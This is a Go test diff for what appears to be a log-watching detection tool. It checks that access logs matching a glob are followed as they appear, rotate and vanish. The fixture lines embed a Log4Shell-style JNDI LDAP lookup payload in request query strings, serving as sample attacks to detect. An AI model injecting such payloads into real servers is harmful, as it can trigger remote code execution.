@@ -100,3 +100,73 @@ func TestWebSourceFollowsGlobAndSkipsCloudflare(t *testing.T) {
 		}
 	}
 }
+
+// Files that match a pattern are followed while they exist, also ones that
+// appear later. What logrotate leaves behind isn't read again.
+func TestWebFilesComeAndGo(t *testing.T) {
+	t.Parallel()
+	dir := t.TempDir()
+	attack := func(file, what string, at time.Time) {
+		t.Helper()
+		f, err := os.OpenFile(filepath.Join(dir, file), os.O_APPEND|os.O_CREATE|os.O_WRONLY, 0o600)
+		if err != nil {
+			t.Fatal(err)
+		}
+		defer f.Close()
+		fmt.Fprintf(f, "45.135.232.10 - - [%s] \"GET /?%s=${jndi:ldap://x/a} HTTP/1.1\" 404 1 \"-\" \"-\"\n",
+			at.Format("02/Jan/2006:15:04:05 -0700"), what)
+	}
+	now := time.Now()
+	attack("a.log", "before-start", now)
+	attack("a.log.1", "rotated-long-ago", now)
+	attack("a.log.2.gz", "compressed", now)
+
+	cfg := config.Default().Sources.Webserver
+	cfg.Paths = []string{filepath.Join(dir, "*")}
+	out, h := make(chan event.Event, 64), event.NewHealth()
+	runSource(t, (&Web{Cfg: &cfg, Out: out, Health: h, Offsets: &memOffsets{}, Logger: quiet(), Now: time.Now,
+		rescan: 40 * time.Millisecond, poll: 10 * time.Millisecond}).Run)
+	expect := func(health string, want ...string) {
+		t.Helper()
+		var got []string
+		for _, ev := range collect(out, len(want)+1, 400*time.Millisecond) {
+			got = append(got, ev.Detail)
+		}
+		if len(got) != len(want) {
+			t.Fatalf("got %q, want %q", got, want)
+		}
+		for i := range want {
+			if !strings.Contains(got[i], "/?"+want[i]+"=") {
+				t.Fatalf("got %q, want %q", got, want)
+			}
+		}
+		if s := h.Snapshot(); len(s) != 1 || !strings.HasPrefix(s[0].Message, health) {
+			t.Fatalf("health = %+v, want %q", s, health)
+		}
+	}
+	expect("following 1 access log(s)")
+
+	attack("b.log", "new-site", time.Now())
+	expect("following 2 access log(s)", "new-site")
+
+	attack("moved.log", "yesterday", now.Add(-24*time.Hour))
+	attack("moved.log", "just-now", time.Now())
+	expect("following 3 access log(s)", "just-now")
+
+	attack("a.log", "last-line", time.Now())
+	if err := os.Rename(filepath.Join(dir, "a.log"), filepath.Join(dir, "a.log.1")); err != nil {
+		t.Fatal(err)
+	}
+	time.Sleep(60 * time.Millisecond) // looks for new files in between
+	attack("a.log", "after-rotation", time.Now())
+	expect("following 3 access log(s)", "last-line", "after-rotation")
+
+	for _, f := range []string{"a.log", "a.log.1", "b.log", "moved.log"} {
+		if err := os.Remove(filepath.Join(dir, f)); err != nil {
+			t.Fatal(err)
+		}
+	}
+	expect("no access log matches")
+	attack("b.log", "back-again", time.Now())
+	expect("following 1 access log(s)", "back-again")
+}
